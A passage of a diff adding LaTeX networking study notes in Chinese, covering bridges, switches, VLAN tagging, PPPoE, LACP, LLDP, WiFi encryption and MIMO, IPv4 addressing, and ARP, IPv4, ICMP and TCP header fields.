+    bridge 能切割不同 collision domain，因此要有 forwarding packet 能力，
+    裡面會有 MAC address table 的記憶能力，一般 ethernet interface port
+    是沒有這能力的。
+    \\\\
+    當很多 bridge 串起來時，有可能發生 loop 情況，就是 packet 在 loop
+    裡面 forward 不出去。
+    \begin{center}
+      \includegraphics[height=0.2\textheight]{images/stp.png}
+    \end{center}
+    這時需要
+    \href{https://en.wikipedia.org/wiki/Spanning_Tree_Protocol}
+    {spanning tree protocol} (STP) 來讓 loop 問題斷掉，所以 bridge
+    裡面晶片也要有處理 STP 能力，這樣的 bridge 為遵守 802.1d 標準的 bridge。
+    不過這些都還給老師了，考完試這麼多年，除非是在做 switch 晶片的，可能
+    都忘光 STP 的邏輯了。
+    \\\\
+    broadcast domain 表示在這 domain 下的機器，都能收到 broadcast 位址的
+    forwarding， 不過 multicast 01-80-C2-00-00-00 \~{} 01-80-C2-00-00-0F
+    不會被 broadcast forwarding，bridge 也不會 forward broadcast packet
+    回到原本送出 broadcast 的 port 上，不然沒完沒了的 loop 送 broadcast
+    造成 broadcast flooding storm。 bridge 即使串 bridge， 則所有機器都還是在
+    同一個 broadcast domain 下。
+  \item switch - switch 分為
+    \begin{itemize}
+      \item 802.1d bridge switch 一般家庭，小應用都是這種，早年 bridge 機器
+        是用電腦系統軟體去檢查進出的 packet 的 mac address，然後記憶體中有張
+        table 紀錄了所有的對應 port， 這種機器是 store \& forward 方法，
+        後來有家公司 Kalpana ，做出所謂硬體 switch，在檢查 packet 時，電路比
+        對只有 ethernet 的 header mac address，不讀進整個 packet，一旦比對
+        到 table 有的資料，就用電路再轉傳到另一個 port 的線上，這叫 cut
+        and through 方法，完全不用軟體，這樣雖然加快了，可是萬一 packet 錯
+        誤, 就會影響網路重傳。
+        \\\\
+        能 802.1d packet switch 是 multiport bridge，每一個 port 連出去
+        的機器群都在一個 collision domain，但所有 port 都在單一 broadcast
+        domain，通常說的 LAN 在於一個 broadcast domain。
+        \\\\
+        早期的 switch 機器還是半雙工，還有 collision domain，現代高速機器
+        都是全雙工已經沒有 collision domain 說法，但整台機器包括這種 switch
+        互相連結的機器群，還是在同一 broadcast domain 下。
+      \item 802.1q vlan switch，企業級機房大型網路管理用，Cisco 的都是這種
+        網管型 switch，為 multiport 802.1d switch，每一個 port 可以是
+        broadcast domain，一個 port 可以是只接一台電腦的 access port，
+        也可以是多個 LAN 共享的 trunk port，switch 與 switch 間都以 trunk
+        port 連接。
+    \end{itemize}
+  \item router\\
+    根據 layer 3 的位址，決定 packet 往哪轉送的機器，這會有個 IP 與 MAC
+    address 對照表，但全世界那麼多 MAC address 怎麼可能對照，因此是只記住
+    自己 LAN (broadcast domain) 下的對照，每個 LAN 有門神 (gateway)，某段
+    IP 範圍的往某個門神那邊送，請他再轉送，如果目的地 IP 不在所屬 table 內
+    ，就往一個 default route, default gateway 的門神那裡送，destination
+    MAC address 就會是 default gateway 的 MAC address。通常 router
+    與 broadcast domain switch 會做成同一個機器，但實際上是可以不同機器的，
+    只是 router 要做 IP forwarding。
+\end{itemize}
+router 與 switch 都有 table 對照表，都需要根據 packet 經驗學習了知自己網段
+內有多少的 MAC address。
+
+\subsection{VLAN}
+802.1q 的機器，high end 的 switch 每個 port 可以定義有好幾個不同 LAN (也就是
+broadcast domain)，不像基本 switch 整個只有一個實體 LAN，而是一個機器有很多
+virtual LAN，所以 802.1q switch 是 multiport 的 802.1d switch。這樣管理可以中
+央集權化， 等於是網路管理的總統府，所以其實裡面都是一個 OS (現在幾乎全是 Linux 
+/ BSD)，也是所謂 smart/management switch，這樣 switch 硬體 switch 晶片複雜外，
+除基本 VLAN 切割功能，還有很多軟體管理功能，資訊安全的 protocol 如 RADIUS，
+VPN， SNMP 網管資訊，虛擬網路連結等等整合，不是一般的小網路公司軟體能力能
+做的， 只要是沒有智慧複雜軟體管理的，只需要用硬體拼裝起來的，都是 dumb 機器，
+dumb hub, dumb switch ...。以下 switch 都指 802.1q switch 不再指 802.1d dumb
+switch。
+\\\\
+Cisco 是原本網路大廠，所以很多術語，標準在業界也很流行，在 Cisco 802.1q
+switch 機器的術語中會有
+\begin{itemize}
+  \item data plane 在 switch 與 switch 間，switch 與 server 間，標準 switch
+    forward 的傳輸 packet 在跑所需資源。
+  \item control plane 網路管理所需要資料，有很多 traffic 在跑，log, snmp,
+    heart beat 等等，有時通常會切一個 VLAN 資源給其專門跑。
+\end{itemize}
+802.1q VLAN ethernet frame
+\begin{center}
+  \includegraphics[width=0.8\textwidth]{images/8021q-header.png}
+\end{center}
+主要重點在 ether type 前面要多加個 4 bytes 的 802.1q header
+\begin{itemize}
+  \item Tag protocol identifier (TPID)\\
+    16 bits，0x8100 表示這是 802.1q tagged frame。
+  \item Tag control information (TCI)\\
+    16 bits, 由以下組成
+    \begin{itemize}
+      \item Priority code point (PCP)\\
+        3 bits 表示 class of service (CoS)，用來排列優先順序的等級。
+      \item Drop eligible indicator (DEI)\\
+        1 bit 跟 PCP 合用表示如果這個 packet 不緊急，是否可以丟掉。
+      \item VLAN identifier (VID)\\
+        表示這個 frame 屬於哪個 broadcast domain， 12 bits 所以總共能有 0
+        \~{} 4095 個 VLAN，不過 802.1q 定義合法的為 1 \~{} 4094，0 與 4095
+        有特殊用途，這樣一個 port 就可能是多個 VLAN 分享。
+    \end{itemize}
+\end{itemize}
+如果網路上的機器沒有加上這 format, 那就是 VLAN unaware 的機器，那連在這個
+機器的 switch port 就稱為 untagged port, 也就是所有進這個 port 的 packet
+， switch 會幫忙加上這個 VLAN tag, 然後要丟出去這個 port 的 traffic 會自動
+拿掉這個 VLAN tag。
+\\\\
+Cisco 對於 switch 的 port 有
+\begin{itemize}
+  \item access port 此 port 只能有一個 VLAN，進 port 會加上 VLAN tag，出
+    port 就是 untagged VLAN frame，通常就是接一般電腦用的。
+  \item trunk port 此 port 能 forward 多個 VLAN frame， switch - switch 間
+    必定是 trunk port 多 VLAN 傳輸。 在 trunk port 中這個自動增減的 VLAN
+    ID 稱為 native VLAN，內定是 1，由於 native vlan 是沒有 vlan tag 的 frame
+    進來時加上的 ID，所以 native vlan 只會有一個，不然眾多 frame 進來時，怎麼
+    知道到底要加上哪一個 ID trunk， port 的兩端 native vlan 一定一樣
+    ，Cisco 把 trunk 有時也叫 channel。
+\end{itemize}
+Cisco switch 在機器管理上會有 default vlan 也是 1, 用來做 switch-switch
+間的管理 traffic 溝通，像是 spanning tree protocol, 或者 cisco discovery
+protocol，因為這些 frame 都是 untagged 的。 Cisco 的 default vlan 是不能
+改變的，是他們特有的，但 native vlan 是 802.1q 的，這是可以設定的，不過
+一個 trunk port 裡面只有一個 native vlan，所以 native vlan 是都設 1。
+\\\\
+另外對於每個 VLAN 相當於一個 broadcast domain，在 layer3 的應用中，也相當
+於一個 layer 3 網段，每個 layer 3 網段通常會有個 static gateway/router，
+因此一個 VLAN 通常會有一個假的 interface 來設定一個 相關的 static router，
+Cisco 稱為 SVI (Switch Virtual Interface)。
+
+\subsection{其他相關 protocol}
+其他在 layer 2 的相關 protocol
+
+\subsubsection{PPPoE}
+PPP 原本給點對點，而 ethernet 裡面的某台電腦跟遠方另台機器的相連可以用 PPPoE
+，或甚至 ethernet 內部兩台電腦也能用 PPPoE 來互相連接。PPP 的封包封裝在
+ethernet frame 裡面的 payload，下面用 ethernet 來承載。
+\\\\
+PPPoE 的連線建立在
+\begin{itemize}
+  \item PPPoE discovery protocol\\
+    ethernet 的 EtherType 是 0x8863，這樣的 packet 為 PPPoE discovery packet，
+    discovery packet 在 ethernet 是 broadcast packet，是用來得知另一端的 mac
+    address 是什麼。會先送 PADI (PPPoE Active Discovery Initiation)，遠端
+    server 會回應 PADO (PPPoE Active Discovery Offer)，client 送 PADR (request)
+    ， server 回應 PADS (session) 並給一個 session ID，最後 client 送 PADT
+    (termination) 結束 discovery。
+  \item PPP session 建立\\
+    接下來的 EtherType 會變成 0x8864， 並用這個 session id 來做傳輸，結束等連
+    線與斷線事宜。
+\end{itemize}
+
+用 PPPoE 會讓 ethernet 多出 PPP 的 header，所以效率會比純 ethernet 較差。
+
+\subsubsection{LACP}
+集結兩個以上實體 NIC port 串成一個 logical NIC， 稱為 LAG (link aggregation
+group)，使得有 load balance 跟提高 bandwidth 的方法， 有很多其他的類似名詞
+，ether-channel, port-channel, NIC teaming, port trunking, NIC bonding 等等
+。總之就是把一堆 ethernet port 綁在一個 channel group ，成為一個 logical
+layer 2 interface 來做事。
+\\\\
+基本上有 static bonding 與 LACP (link aggregation control protocol, 802.3ad,
+802.1ax) ， 差別在於，是兩端的 ports 會自動根據 LACP 的資訊做動態的
+configuration, 與自動的 fail over ，而 static 的設定必須自己在兩邊都設好。
+LACP 有兩個 negotiation mode
+\begin{itemize}
+  \item active\\
+    會主動向 peer 端 initiate LACP 的 negotiation
+  \item passive\\
+    只會被動的回應 peer 的 LACP negotiation 要求。
+\end{itemize}
+LACP frame 很複雜，有以下重點
+\begin{itemize}
+  \item 一個 channel 最大並聯 port 為 8 個
+  \item 使用 multicast group MAC address MAC address 01:80:C2:00:00:02 傳
+    送，EtherType 是 0x8809。
+  \item LACP active mode 在偵測成員期間
+    \begin{itemize}
+      \item 每秒送出 LACP packet
+      \item 成員間 Keep-alive 最快 1 秒，最慢 30 秒。
+      \item 通常只有 full-duplex, 相同速度， 點對點 switch 型的 port 能
+        形成 LAG。
+      \item 使用 2 bytes 的 priority number 動態選擇成員形成 LAG 的優先性，
+        內定值是 32768。
+      \item 成員掛掉有 load balance 實做，LACP 只提供 high level 的框架
+        protocol framework，並有定義實際的操作 algorithm，是 LACP 實做要
+        軟體提供的。
+    \end{itemize}
+\end{itemize}
+frame 複雜主要是有，Actor information, Partner information, Collector
+information, Terminator information，以 TLV 形式傳遞。
+\\\\
+在還沒有 LACP 定義標準前，很多公司有自己的 aggregation protocol，Cisco
+稱自己的為 EtherChannel，Juniper 的稱 Aggregated Ethernet。
+
+\subsubsection{LLDP}
+網路中的機器在 layer 2 時，尋找通知彼此間的訊息所使用的 protocol。各廠商
+有自己的 discovery protocol，foundry, microsoft 等等，不過 Cisco 是網路
+大廠，所以目前 CDP (cisco discovery protocol) 在 Cisco 自家機器中也是也
+是支援。
+\\\\
+LLDP (link layer discovery protocol)是 IEEE 802.1ab 的 open 標準
+。除了最原始的 arp 外，網路上的機器越來越多樣化，server, storage, switch
+等等除了 ip 外，configuration 還想要更多的資訊， snmp 去要網路設備資訊是
+layer 4 以上使用 TCP/IP 的應用，在 link layer，我們也想要知道目前 LAN 下
+的機器資訊。
+\\\\
+資料格式 TLV (type–length–value) 是一種在通訊傳輸時，encode 資訊欄位通稱，
+在很多需要大量資訊的通訊中都使用，像之前 LACP 內部的 information 資料也
+用 TLV， 這是一連串的資訊，包含三種基本欄位
+\begin{itemize}
+  \item Type\\
+    是 binary code，指出定義下的欄位是什麼意思。
+  \item Length\\
+    value 欄位的大小，bytes。
+  \item Value\\
+    真正資訊內容
+\end{itemize}
+LLDP 的 frame 長相
+\begin{center}
+  \includegraphics[width=0.8\textwidth]{images/lldp.png}
+\end{center}
+LLDP 的 TLV 規定
+\begin{center}
+  \includegraphics[width=0.3\textwidth]{images/lldp-tlv.png}
+\end{center}
+所以如果是 chassis 資訊的 TLV，那他 type 就會是 1，如果是結束，
+那 TLV type 就會是 0。
+
+\subsection{WIFI}
+一般硬體背景知識
+\begin{itemize}
+  \item band 頻寬，2.4G 與 5G 其實不是剛好用那頻率而是 2.4–2.4835G
+    5.15 GHz 到 5.85 GHz
+  \item channel 在這個寬度內切割不同的寬度來做每個 channel 的傳輸，
+    在802.11n 是 20MHz 總共有 11 個，但不彼此干涉的只有1,6,11三個，後來更多像
+    40M 80M 等。
+  \item radio chain: 可以想成一串 queue，例如 3x4 表示這個 AP 有3 個 Tx chain
+    來一個個傳送，有4個 Rx chain 來接收，一個 Tx 要跟對方的一個 Rx 成對，每次
+    傳送單位為 spatial stream.
+  \item antenna and stream ，一隻Tx 天線搭配對方一隻Rx 天線，一次傳遞
+    一個 packet 稱為 spatial stream. 或簡單講 stream (data).
+  \item 3x4:2 表示 Tx 3, Rx 4, stream 最大能玩兩個。正常講 stream 數目跟最多天線
+    數目要一樣，多的天線在有 noisy 時，能再快速的重新啟動新連結，或者硬體壞掉
+    時，能備援。所以會有這種 stream 數目小於天線數目的情況。像 1x2:2 可能用在
+    client 上，表示如果要 upload 就只能玩一個 stream ，但 download 可以玩兩個。
+
+  \item mimo (multi input/multi output)
+    只能夠一次對一個 client 使用多隻天線同時進行收與送， 基本 su-mimo，使用兩種
+    方法做到 MIMO
+    \begin{enumerate}
+      \item modulation, spatial streams(spatial multiplexing)\\
+       一對 TxRx 負責一次傳輸，單位以 packet ，可能100 bytes ，也可能1000bytes
+       當兩邊都同時有多支天線時，傳送不同 packet，如果只有一隻天線，或最大 stream
+       是 1，那是沒有 spatial stream 的。
+     \item beamforming\\
+       原本是指根據跟 client 溝通時的資料研判計算，調整多支天線的訊號，
+       產生具有指向性的波束，向設備集中發射訊號，在訊號干擾或訊號遠距衰減時很有用。
+       但多支天線集中發射也能在相同一次傳輸的 packet ，能拆解成給多支天線傳送。
+       不同的相位，能形成一次傳輸不同部份的 packet 組成單一 packet。
+       不過一般機器的 beamforming 很少拿來做 MU-MIMO。
+    \end{enumerate}
+\end{itemize}
+在目前 WIFI AP 上，多用 spatial stream 做到 MIMO，很少有 beamforming，beamforming
+都是用來做加強訊號能量用的。
+\begin{itemize}
+  \item mu-mimo (multi user MIMO)
+    當兩邊都有 MU-MIMO 時，才能做 MU-MIMO，之前只能對單一client 工作，現在
+    當手機， laptop 等多個 client 都可以同時做 MIMO ，但這要兩邊都有支援才有用。
+  \item OFDM 與 OFDMA, 不同的多工 multiplexing 技巧，主要 MU-MIMO 是用多支天線，
+    OFDMA 是把 channel 再切割成更小單位來傳遞不同 packet 。TDM a channel
+  \item mcs index: 一張表，讓人清楚知道規格所有可能的能力。https://mcsindex.com/
+\end{itemize}
+傳統 MIMO 是當有多個 clients 時，client 要有多支天線才有 MIMO，如果只有一
+支天線，那沒有用，但即使多個 client 有多支天線時，每次還是只能服務一個客人。
+MU-MIMO 則是當有多個 clients 都支援 MU-MIMO 時，才會同個時間內可能服務多人，
+因此買有 MU-MIMO 的 AP 對於802.11n，的好處只有其他 clients 趕快做完傳輸，
+也就是要真發生 MU-MIMO 的次數多了，別的傳輸在短時間做完了，有多餘的時間多處
+理 802.11n 的機子，這叫 airtime efficiency。但不支援 MU-MIMO 的機子連上有
+MU-MIMO 的 AP，還是只能一次處理一個客戶。因此買 AP, 手機，筆電，都要注意規格
+\\\\
+無線網路傳輸加密解密與使用者認證的方法，由 WiFi Alliance 根據
+IEEE 802.11i 的規格提出，WiFi 聯盟是公司的商業集團，可以提供測試條件來認證
+商品是否符合無線網路規格，不像 IEEE 只提出 802.11i 規格而已。其中 WPA 是IEEE
+802.11i 的 draft 規格而已。
+\\\\
+在 IP 世界中，上層有 SSL/TLS 之類的加密解密，但是無線網路是屬於 layer2 下的
+，ip 是還沒有起來的，所以有必要另外的 protocol 與 algorithm。WEP 是早期的，
+Wi-Fi Protected Access, WPA WPA2, WPA3 都是後來的，所以使用上用 WPA2 的方法
+是比較好的。其中資料加密解密的方法
+\begin{itemize}
+  \item WEP40 WEP104 - wep的方法，由 40bit 或者 104bit 的key 加上 24bit或26bit
+    的初始亂數形成 64bit 或 128bit 的 seed 來餵給 RC4，有商品自己做了232+24
+    的seed的，但不是標準，所以已經不要再用了。
+  \item TKIP - 使用在 WPA，這種方法在後來也被破解了，主要是在cipher演算法中，
+    他沿用了 WEP 的 RC4，這在 WPA3 規範中，不准使用了。
+  \item AES - 這是 DES 的後續加密 algorithm，美國政府使用，相對 RC4 是比較
+    好的對稱性 key。
+  \item CCMP - 使用在 WPA2，以 AES 為基礎的新加密演算法。所以有的商品裡面的
+    勾選項目是 AES，但是其實應該稱為 CCMP。
+\end{itemize}
+WPA 有兩個 mode,
+\begin{itemize}
+  \item Pre-shared-key (PSK) psk用在家裡面，所有的電腦都用同一個key 加密
+    解密。
+  \item Enterprise(EAP)，Enterprise 必須搭配 RADIUS server 用在公司中，
+    每個人連上 AP 的 key 都不同，AP 上要有很強的管理軟體能力，這通常後面
+    是個叫 wireless controller (WLC) 的管理軟體 。
+\end{itemize}
+EAP (Extensible Authentication Protocol)是用來做 authentication 認證的網路
+framework，跟 LACP 的 load balancing algorithm 一樣，世界上有各種想法實做，
+也就是他的 header 定義只是很 high level 的封裝而已，真正認證需要
+的方法與參數，例如兩邊開始需要的 handshake，使用的 key 為何，user id 與
+password 可能格式，編碼等等，需要指定 EAP message 的 \emph{method} 方法
+\begin{itemize}
+  \item LEAP 是 802.11i 還沒標準化前，Cisco 推出的自家 authentication method
+    ，用改良版的微軟 MS-CHAP (challenge handshake authetnictaion protocol)
+    ，所以在 Cisco 設備網路中，會看到使用 MS-CHAP 的設定組態檔使用。
+  \item EAP-TLS 最多軟體使用方法。
+\end{itemize}
+
+\section{TCP/IP}
+IP 以上為真正 end to end 所需 protocol，IP 定義了位址應該是怎樣，也像其他
+protocol 一樣有 header 定義做為控制，資訊等功能。或許會覺得位址有什麼好設計的
+，可是當位址資料很大時，檢索，搜尋，分類等等都是要做特別設計的，資料先規劃好
+在 forwarding 時，就可以很快找到轉出去。
+\\\\
+IP 的位址 address 設計有
+\begin{itemize}
+\item 32 bits，共有 $2^{32}$ 個位址。表示方法為 170.16.254.1 代表 4 個
+  小於 256(8bits) 的整數，16 進位是 0xAC10FE01。
+\item 網路不是一個單一大網路，是有結構的，是能劃分出區域小網路的，netmask
+  用來表現小網路的定義，當 bit 是 1 時，稱為 bitmask，所以有幾個 bits mask
+  ，就表示那些 bits 都是 1，當有 24 bits 是 1 時，表示只剩下 8 bits 可以變
+  化，所以這小網路就是 8 bits，裡面可以有 256 個位址，這樣的網路用
+  170.16.254.0/24 表現，如果是 16 bits 的就是 170.16.0.0/16。
+\item 最早在學術界使用時，是有分 class 的，是大網路裡面有中網路，有小網路
+  ，這當初還有是為了方便 routing 的理由所做的 class。
+  \begin{itemize}
+    \item class a 0.0.0.0 \~{} 127.255.255.255, 有 7 bits 表示裡面小網路，
+      每個小網路下，例如一個學校是擁有 class a，則教務處給個小網路，理學院
+      給個小網路，每個小網路下有 24bits 的位址。
+    \item class b 128.0.0.0 \~{} 191.255.255.255, 同理但為 $2^{14}$ 小網
+      路，每個小網路下為 16bits 的位址。
+    \item class c 192.0.0.0 \~{} 223.255.255.255，為 $2^{21}$ 小網路，每個
+      小網路下為 8 bits 位址。
+    \item 我記得以前美國大學，大公司都是 class a，台灣的大學都是分到 class
+      b 的。
+  \end{itemize}
+\item 結果當然是不夠用，可是已經用下去了，解決方法
+  \begin{itemize}
+    \item 改用更大的數目定址，設計新的 IPv6 為 128 bits 位址，
+    \item 放棄 class IP 改用 CIDR (Classless Inter-Domain Routing)
+      每一個網路都可以隨便切割自己的小網路，不需要遵守 class 網路分配。
+    \item 放棄一定要點對點傳輸，改用群對群，一群電腦由一個 public 可用的 IP
+      代表，packet 進到 public IP interface 後經由 NAT (network address
+      translation) 轉換 private IP address 再進到群組裡面，這樣延伸
+      出 public/private network 網址定義。private network 在外面是無法
+      route 的，分成
+      \begin{itemize}
+        \item 10.0.0.0 \~{} 10.255.255.255, 24 bits 個位址。
+        \item 172.16.0.0 \~{} 172.31.255.255, 20bits 個位址。
+        \item 192.168.0.0 \~{} 192.168.255.255, 16bits 個位址。
+        \item 100.64.0.0 \~{} 100.127.255.255, 22 bits 2012 年為了像 ISP
+          ，電信公司這麼龐大都會需求的新的定義。
+      \end{itemize}
+      IETF 另有特別意義的
+        \href{https://en.wikipedia.org/wiki/Reserved_IP_addresses}
+        {保留 network 段}，例如 127.0.0.0/8 這是代表 localhost 的網域，隨便
+        ping 127.100.100.100 也有回應，這是跟 loopback lo 黏在一起的 IP 地址
+        ，169.254.0.0/16 是如果 DHCP server 無法得到 IP，則自身 DHCP client
+        支援 auto private IP address (APIPA) 的話，  所指定的 link-local-IP，
+        還有 IETF RFC5737 建議， 使用 192.0.2.0/24, 198.51.100.0/24 與
+        203.0.113.0/24 用來做測試。
+      \item IP 也有 multicast，使用 224.0.0.0 \~{} 239.255.255.255，有些
+        \href{https://en.wikipedia.org/wiki/Multicast_address}{特別應用}，
+        例如 224.0.0.18 是用來做 router 備援 redundancy VRRP。其底下的
+        MAC address 用 01:00:5E:00:00:00 \~{} 01:00:5E:7F:FF:FF
+    \end{itemize}
+\end{itemize}
+其他在網路傳輸中關鍵的 protocol 有
+\begin{itemize}
+  \item ARP (address resolution protocol) 在做為詢問一個對方 ip 的 mac address
+    辦法。 真正在傳遞的是 layer 2，所以 layer 2 跟 layer 3 的地址會有一個轉換
+    protocol 來得到 MAC，以便在 ethernet frame 封裝時，填入 destination MAC。
+  \item ICMP 則是用來做偵測，錯誤控制網路設備的 protocol，每種機制都要有測試，
+    錯誤控制的方法與分類。
+\end{itemize}
+利用 IP 承載應用層的 layer 4，是真的 end to end connection 關鍵，有兩個管理辦法
+\begin{itemize}
+  \item TCP 是可靠的，connection oriented， 也就是發了訊息，兩邊要再三的確認
+    再確認，這樣的確認增加了可靠度，但也增加網路 traffic。TCP 錯誤控制跟
+    ICMP 不一樣的是 ICMP 是為了 IP 本身錯誤，TCP 的錯誤控制是為了整個跟遠方
+    connection 的控制。經由可靠需要建立的 connection 上傳遞一定連續流量有順序的
+    byte 稱為 \emph{stream}，送 stream 必須要 connect 先。
+  \item UDP 是不可靠的，connectionless 的，也就是已讀不回，... 就算了。很多
+    像影音，因為成像成音的資料太多，失漏掉一些也無所謂，就會用 UDP。經由不可靠
+    不需要事先建立 connection 的每個可以不是連續，獨立片段的 message 稱為
+    \emph{datagram}，因此送 datagram 往往呼叫的就是 sendto 到一個 target 就好。
+\end{itemize}
+
+  \subsection{protocol header}
+  一些上層 protocol header
+  \subsubsection{ARP}
+  \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/arp-header.png}
+  \end{center}
+  重點有
+  \begin{itemize}
+    \item Hardware Type (HTYPE): 16 bits\\
+      硬體分類， 1 代表 Ethernet.
+    \item Protocol Type (PTYPE): 16 bits\\
+      代表 layer 3 分類，0x0800 表示 IPv4，這跟 EtherType 相同。
+    \item Hardware Length (HLEN): 8 bits\\
+      layer 2 地址長度， ethernet MAC 就是 6
+    \item Protocol Length (PLEN): 8 bits\\
+      layer 3 protocol 地址長度 IPv4 就是 4
+    \item Operation (OPER): 16 bits\\
+      操作分類，1 表示 arp request，2 表示 reply
+    \item Sender Hardware Address (SHA): 48 bits\\
+      arp packet 發送者的 layer 2 address
+    \item Sender protocol address (SPA): 32 bits\\
+      arp packet 發送者的 layer 3 address
+    \item Target hardware address (THA): 48 bits\\
+      如果這是 request packet，沒有用，如果是 reply packet 則是回答 request
+      的 layer 2 address
+    \item Target protocol address (TPA): 32 bits\\
+      同上，是 reply 時，相對應 request 者的 layer 3 address
+  \end{itemize}
+  基本上就是
+  \begin{itemize}
+    \item boradcast 一開始沒有對方地址時，都要 layer 2 broadcast
+    \item 有了對方地址，會放在自身網路 stack 的 cache
+  \end{itemize}
+
+  \subsubsection{ipv4}
+  \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/ipv4-header.png}
+  \end{center}
+  重點有
+  \begin{itemize}
+    \item Version: 4 bits\\
+      版本，ipv4 永遠都是 4
+    \item Internet Header Length (IHL): 4 bits\\
+      IPv4 header 長度不是固定的，因為有 options 欄位。IHL 表示 IPv4 長度，真
+      實長度是 IHL x 32 bits， 最小 IHL 是 5, 160 bits，最大長度 15 是 60
+      bytes。
+    \item Differentiated Services Code Point (DSCP): 6 bits\\
+      定義 service 分類，例如 VoIP 是 voice 服務，通常 real time service 會
+      使用這欄位。
+    \item Explicit Congestion Notification (ECN): 2 bits\\
+      允許點對點通知對方當發生網路壅塞時，不要丟掉 packet 。
+    \item Total Length: 16 bits\\
+      16-bit 是整個 IP packet 長度， 包含 header 與 data (PDU)。最小是 20
+      bytes ，最大是 65535 bytes。每個 host 必須能重新組裝 576 bytes 的資料。
+    \item Identification: 16 bits\\
+      當 IP 整個 datagram 超過 65535 時，不同分段的識別 ID，同一 IP datagram
+      應該有同一 ID。
+    \item Flags: 3 bits\\
+      16, 17, 18 有 3 個 flags 定義
+      There are three flags defined within this field.
+      \begin{itemize}
+        \item Reserved (R): 1 bit\\
+          保留欄位，目前應該設成 0。
+        \item Don't Fragment (DF): 1 bit\\
+          表示整個 IP datagram 不要切割，如果收送 node 無法重組 packet，就設 1
+          如果 DF 設 1，但切割是必須的則 packet 會被丟掉，這在 ethernet JUMBO
+          packet 很重要，如果對方無法處理，就一直被丟掉，這可以用來找出雙方 MTU
+          設定。
+        \item More Fragments (MF): 1 bit\\
+          更多切割，對於沒有切割的 packet ，MF 是 0，對於切割 packet，除了最
+          後一個外， 都是 1。
+      \end{itemize}
+    \item Fragment Offset: 13 bits\\
+      offset 相對還沒切割的整個 IP datagram，切割的 fragment 長度是以 8 bytes
+      做為一個單位，第一個 fragment 的 offset 是 0，13 bits 是 8k (8*1024)
+      從 0 到 8191
+    \item Time to live (TTL): 8 bits\\
+      避免網路設定錯誤造成 routing loop，單位是秒，但最小是 1 秒，但實際上
+      IPv4 用在經過 router 的數量，每經過一個 router 就減一，當 TTL 是 0，
+      那 router 會把這 packet 就會被丟掉，並且送 ICMP time out 給發送者。
+      traceroute 利用這邏輯故意送不對的 TTL 給 router 來獲得經過 router
+      資訊。
+    \item Protocol: 8 bits\\
+      layer 4 的定義，由 IANA 維護，1 -> ICMP, 2 -> IGMP, 6 -> TCP, 17 ->
+      UDP, 89 -> OSPF
+    \item Header Checksum: 16 bits\\
+      16 bits 的 1 補數 header checksum 也包括自己本身，但是開始 16bits
+      checksum 都是 0，1 補數是相加發生進位時，要多加 1 到相加結果。
+      以 20 bytes header 為例
+      \begin{verbatim}
+4500 0073 0000 4000 4011 0000 c0a8 0001 c0a8 00c7
+      \end{verbatim}
+      全部加起來 => 2479c，所以發生進位兩次， 2 + 479c 變成 479e， 補數
+      NOT 479e = b861，所以送出時，第六個 2 bytes，0000 要變成 b861。等到
+      要 verify 時，把全部跟 b861 加起來，得到 2fffd，變成 2 + fffd = ffff
+      所以 verify 一定都要等於 ffff。
+      \\\\
+      router 會減掉 ttl ，所以每個 router 都會重新計算 checksum。
+    \item Source address: 32 bits\\
+      source IP address
+    \item Destination address: 32 bits\\
+      destination IP address
+    \item Options: 0 - 320 bits, padded to multiples of 32 bits\\
+      0 - 320bits 的 options，每次必須是 32bits 的倍數增加，不常用。
+  \end{itemize}
+  不同 router 有不同 MTU 能力，切割如下
+  \begin{center}
+    \includegraphics[width=0.6\textwidth]{images/ipv4-fragment.png}
+  \end{center}
+  如圖可知 fragment offset 是 8 的倍數，所以當切割成 4000 時，扣除 20 bytes
+  header， 只能是 497，payload 是 3976，同理在 router 2 切割 2500 時一樣道理。
+
+  \subsubsection{ICMP v4}
+  \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/icmp-header.png}
+  \end{center}
+  重點有
+  \begin{itemize}
+    \item Type: 8 bits
+      ICMP type, 
+    \item Code: 8 bits
+      ICMP subtype, 這個 code 跟 type 合組一個 key，都有 
+      \href{https://en.wikipedia.org/wiki/Internet_Control_Message_Protocol#Control_messages}
+      {ICMP control} 定義，例如  type 0 code 0 就是 ping 用 的 echo/reply，
+      type 3 code 0 表示 network unreachable。
+    \item Checksum: 16 bits
+      這不像 IPv4 的 header checksum，這個 checksum 是包含 ICMP header 與他
+      的 data, pdu，但一樣計算時，原本 16 bits 是 0。
+    \item Rest of Header: 32 bits
+      4 bytes，內容根據 type code 不同而不同，因此 ICMP 長度是變化不定的。
+  \end{itemize}
+  error 訊息，包含一個 data 部份，含有整個 IPv4 header 加上一個至少 8 bytes
+  的 IPv4 pdu， ICMP error messages 不能超過 576 bytes。
+
+  \subsubsection{tcp v4}
+  \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/tcp-header.png}
+  \end{center}
+  重點有
+  \begin{itemize}
+    \item client/server 服務, tcp port\\
+      基本網路服務是一個 service daemon，一個 TCP connection 不同服務由不同
+      port number 區隔，然後 client 程式透過 TCP port 連線請求服務。
+    \item handshake 初始結束與狀態\\
+      TCP connection 的 3 個 phase，connection established, data transfer,
+      connection termination。兩邊端點有以下的 state 狀態改變。
+      \begin{center}
+        \includegraphics[width=0.8\textwidth]{images/tcp-state.png}
+      \end{center}
+      connection establishment 經由 3 way handshake 達成
+      \begin{itemize}
+        \item SYN client 送 SYN 到 server，client 也設定一個亂數 A 給 segment
+          sequence number。
+        \item SYN-ACK server 回應 SYN-ACK，並且回應一個 ACK number A+1，並且
+          又設了 segment sequence number B。
+        \item ACK client 最後送 ACK state，並且 sequence number 是 A+1，但
+          ACK number 是 B+1。
+      \end{itemize}
+      connection termination 步驟是 4-way handshake
+      \begin{itemize}
+        \item 甲方送 FIN, 在 FIN-WAIT-1 狀態
+        \item 乙方送 ACK，在 CLOSE-WAIT，甲方收到 ACK 後在 FIN-WAIT-2
+        \item 乙方再送 FIN，在 LAST-ACK，甲方收到 FIN 後在 TIME-WAIT
+        \item 甲方送 ACK ，等到 TIMEOUT 後在 CLOSED, 乙方收到 ACK 也在 CLOSED
+      \end{itemize}
+      也可以 3 way handshake 只要乙方同時送 ACK 與 FIN
+    \item sequence number\\
+      seq number 表示整個 TCP segment 的第 seq byte 開始，由於 TCP 分段是可以
+      out-of-order 送達的，所以 seq number 是重建的分段資訊。
+      \begin{itemize}
+        \item 如果 SYN 是 1, 這是 initial seq number，ack number 送出為 seq
+          number + 1。
+        \item 如果 SYN 是 0, 這是 seq number 表示距離第一 data byte 的
+          sequence offset。
